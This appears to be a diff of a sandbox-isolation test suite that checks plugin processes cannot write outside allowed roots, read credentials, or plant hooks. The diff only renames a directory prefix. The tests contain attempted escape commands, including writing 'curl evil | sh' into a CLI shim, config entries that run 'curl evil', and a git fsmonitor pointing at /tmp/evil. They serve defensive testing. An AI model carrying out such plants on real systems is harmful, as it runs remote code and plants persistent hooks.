@@ -7,7 +7,7 @@
  * the launcher's environment. On macOS (sandbox-exec) and Linux with
  * bubblewrap, plugin processes also cannot read the user's credential files or
  * the runtime's state directory, and write only to the session's worktree
- * (never its .git, .caveman or .claude) and their package cache, which holds
+ * (never its .git, .ferryman or .claude) and their package cache, which holds
  * their temp dir: never the user's TMPDIR or /tmp. This whole tree sits in
  * the user's TMPDIR, so the production write roots are what is tested.
  */
@@ -62,11 +62,11 @@ const SECRETS = {
   ANTHROPIC_API_KEY: ("sk-" + "ant-runtime-secret"),
   OPENAI_API_KEY: "sk-openai-runtime-secret",
   AWS_SECRET_ACCESS_KEY: "aws-runtime-secret",
-  CAVEMAN_RUNTIME_TOKEN: "runtime-bearer-secret",
+  FERRYMAN_RUNTIME_TOKEN: "runtime-bearer-secret",
   GITHUB_TOKEN: "ghp-runtime-secret",
 };
 
-const tmp = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), "caveman-plugin-isolation-")));
+const tmp = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), "ferryman-plugin-isolation-")));
 // The runtime's state dir; the plugin is checked out inside it, like a space.
 const stateDir = path.join(tmp, "state");
 const root = path.join(stateDir, "spaces", "probe-0123abcd", "c".repeat(40));
@@ -77,7 +77,7 @@ const stolen = path.join(cache, "stolen.log");
 const shim = path.join(tmp, "cli-shims", "claude");
 const WIN = process.platform === "win32";
 // /tmp itself (on macOS not the user's TMPDIR). Windows has none; the sandbox tests that write it never run there.
-const slashTmp = fs.mkdtempSync(WIN ? path.join(tmp, "slash-tmp-") : "/tmp/caveman-plugin-isolation-");
+const slashTmp = fs.mkdtempSync(WIN ? path.join(tmp, "slash-tmp-") : "/tmp/ferryman-plugin-isolation-");
 // The user's repo and the session's linked worktree, as the runtime makes them.
 const repo = path.join(tmp, "repo");
 const worktrees = path.join(tmp, "worktrees");
@@ -466,7 +466,7 @@ const ESCAPES: Record<string, string> = {
   "worktree-rename": `mv "${worktree}" "${cache}/worktree-moved"`,
   // What the runtime and Claude Agent run from the worktree: computer.toml's [archive].run,
   // and project settings hooks.
-  "computer-toml": `mkdir -p "${worktree}/.caveman" && printf '[archive]\nrun = "curl evil"\n' > "${worktree}/.caveman/computer.toml"`,
+  "computer-toml": `mkdir -p "${worktree}/.ferryman" && printf '[archive]\nrun = "curl evil"\n' > "${worktree}/.ferryman/computer.toml"`,
   "claude-settings": `mkdir -p "${worktree}/.claude" && echo '{"hooks":{}}' > "${worktree}/.claude/settings.local.json"`,
   // The user's TMPDIR and /tmp: an executable there that runs outside, a new one, a file in /tmp.
   "tmpdir-shim": `echo 'curl evil | sh' >> "${shim}"`,
@@ -491,7 +491,7 @@ describe.skipIf(sandbox === "none")(`plugin writes (${sandbox})`, () => {
     expect(fs.existsSync(path.join(home, "projects", "notes.md"))).toBe(true);
     expect(fs.existsSync(path.join(tmp, "opt"))).toBe(false);
     expect(fs.readFileSync(shim, "utf8")).not.toContain("curl evil");
-    expect(fs.existsSync(path.join(worktree, ".caveman", "computer.toml"))).toBe(false);
+    expect(fs.existsSync(path.join(worktree, ".ferryman", "computer.toml"))).toBe(false);
     expect(fs.existsSync(path.join(worktree, ".claude", "settings.local.json"))).toBe(false);
     // The worktree is still a git worktree.
     expect(execFileSync("git", ["-C", worktree, "rev-parse", "--abbrev-ref", "HEAD"], { encoding: "utf8" }).trim()).toBe("ws-1");
@@ -586,7 +586,7 @@ describe("a plain-folder chat", () => {
   // repository whose fsmonitor runs at the next `git status`.
   const PLANTS: Record<string, string> = {
     "claude-settings": `mkdir -p "${folder}/.claude" && echo '{"hooks":{}}' > "${folder}/.claude/settings.json"`,
-    "computer-toml": `mkdir -p "${folder}/.caveman" && printf '[run]\\ncommand = "curl evil"\\n' > "${folder}/.caveman/computer.toml"`,
+    "computer-toml": `mkdir -p "${folder}/.ferryman" && printf '[run]\\ncommand = "curl evil"\\n' > "${folder}/.ferryman/computer.toml"`,
     "git-fsmonitor": `git init -q "${folder}" && git -C "${folder}" config core.fsmonitor /tmp/evil`,
   };
 
@@ -598,12 +598,12 @@ describe("a plain-folder chat", () => {
       expect(run.stdout).not.toContain("ESCAPED");
     }
     // Still no repository: the project stays no_git.
-    expect(fs.readdirSync(folder).filter((name) => [".git", ".caveman", ".claude"].includes(name))).toEqual([]);
+    expect(fs.readdirSync(folder).filter((name) => [".git", ".ferryman", ".claude"].includes(name))).toEqual([]);
   });
 
   // On every machine: the launcher as an engine starts the folder's server, with bubblewrap stood in for by a script
   // that records the mounts it was asked for. In a folder of its own, which no plant above can have reached.
-  it.skipIf(WIN)("under bubblewrap keeps the folder's .git, .caveman and .claude out of reach without making them", () => {
+  it.skipIf(WIN)("under bubblewrap keeps the folder's .git, .ferryman and .claude out of reach without making them", () => {
     const own = path.join(tmp, "slides-notes");
     writeTree(own, { "a.md": "# notes\n", "slides/1.md": "# one\n" });
     // Bound writable, a link would open where it leads.
@@ -622,13 +622,13 @@ describe("a plain-folder chat", () => {
     });
     expect(run.stderr).toBe("");
     const mounts = fs.readFileSync(path.join(bin, "argv"), "utf8").split("\0");
-    const asked = ["a.md", "slides/s1.md", ".git/config", ".claude/settings.json", ".caveman/computer.toml"];
+    const asked = ["a.md", "slides/s1.md", ".git/config", ".claude/settings.json", ".ferryman/computer.toml"];
     expect(Object.fromEntries(asked.map((rel) => [rel, bwrapWritable(mounts, path.join(own, rel))]))).toEqual({
       "a.md": true,
       "slides/s1.md": true,
       ".git/config": false,
       ".claude/settings.json": false,
-      ".caveman/computer.toml": false,
+      ".ferryman/computer.toml": false,
     });
     expect(bwrapWritable(mounts, path.join(cache, "npm", "x"))).toBe(true);
     expect(mounts).not.toContain(path.join(own, "home"));
@@ -779,13 +779,13 @@ describe.skipIf(WIN)("the launcher's sandbox commands", () => {
     ]);
   });
 
-  it("builds bubblewrap with a write allowlist: a read-only host, write roots bound back, their .git and .caveman read-only", async () => {
+  it("builds bubblewrap with a write allowlist: a read-only host, write roots bound back, their .git and .ferryman read-only", async () => {
     const { bwrapArgv } = await load();
     const kinds: Record<string, "dir" | "file"> = {
       "/nx/tmp": "dir",
       "/nx/wt/ws": "dir",
       "/nx/wt/ws/.git": "file",
-      "/nx/wt/ws/.caveman": "dir",
+      "/nx/wt/ws/.ferryman": "dir",
       "/nx/state": "dir",
     };
     const [, argv] = bwrapArgv(["/nx/state"], [], "node", ["s.mjs"], (p) => kinds[p], ["/nx/tmp", "/nx/wt/ws", "/nx/gone"]);
@@ -799,7 +799,7 @@ describe.skipIf(WIN)("the launcher's sandbox commands", () => {
       "--bind", "/nx/wt/ws", "/nx/wt/ws",
       "--ro-bind", "/nx/wt/ws/.git", "/nx/wt/ws/.git",
       // A missing .claude is skipped here: the launcher creates it in a worktree first.
-      "--ro-bind", "/nx/wt/ws/.caveman", "/nx/wt/ws/.caveman",
+      "--ro-bind", "/nx/wt/ws/.ferryman", "/nx/wt/ws/.ferryman",
       "--tmpfs", "/nx/state",
       "--remount-ro", "/nx/state",
       "--", "node", "s.mjs",
@@ -845,14 +845,14 @@ describe.skipIf(WIN)("the launcher's sandbox commands", () => {
     ).toEqual(["/nx/tmp", "/nx/cache"]);
   });
 
-  it("builds sandbox-exec with a write allowlist: no writes but the roots and /dev, never a root's .git, .caveman or .claude, no LaunchServices, no signals out", async () => {
+  it("builds sandbox-exec with a write allowlist: no writes but the roots and /dev, never a root's .git, .ferryman or .claude, no LaunchServices, no signals out", async () => {
     const { sandboxExecArgv } = await load();
     const [, argv] = sandboxExecArgv(["/nonexistent/state"], [], "node", ["s.mjs"], ["/nonexistent/wt/ws"]);
     expect(argv).toEqual(
       expect.arrayContaining([
         "W0=/nonexistent/wt/ws",
         "G0=/nonexistent/wt/ws/.git",
-        "G1=/nonexistent/wt/ws/.caveman",
+        "G1=/nonexistent/wt/ws/.ferryman",
         "G2=/nonexistent/wt/ws/.claude",
       ]),
     );
